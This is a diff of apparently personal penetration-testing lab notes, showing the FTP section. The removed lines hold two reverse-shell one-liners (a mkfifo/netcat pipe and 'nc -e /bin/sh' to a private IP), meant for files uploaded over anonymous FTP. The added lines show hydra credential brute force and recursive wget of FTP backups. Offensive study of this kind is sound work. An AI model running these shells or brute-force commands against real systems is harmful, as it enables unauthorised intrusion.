@@ -30,15 +30,22 @@ snmp-check 192.168.169.42
 ```
 
 ### 21/tcp (FTP)
-ftp via anonymouse
-- if we can login, try upload a reverse file .
-- the default dic for anonymouse connection is “/var/ftp” → may be useful in LFI attack
--  we can also upload files with the same file name as we've known and see if we can get reverse shell from the target
-- -- e.g 
-                      “product-control” file:       `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bash -i 2>&1|nc 192.168.45.220 1234 > /tmp/f`
-                      “web-control” file:        ` nc -e /bin/sh 192.168.45.220 1235`
-- FTP bruteforce for username and password 
+```
+///anonymouse login
+ftp anonymous@192.168.x.x
+
+///FTP bruteforce for username and password 
 `hydra -C /usr/share/seclists/Passwords/Default-Credentials/ftp-betterdefaultpasslist.txt ftp://192.168.243.183`
+
+///Download all files from FTP folder
+wget -r ftp://anonymous:@192.168.218.157/backup
+
+///Try to upload a file
+put <local file>
+
+///
+The default dic for anonymouse connection is “/var/ftp” → may be useful in LFI attack
+```
 
 
 ### 22/tcp (SSH)
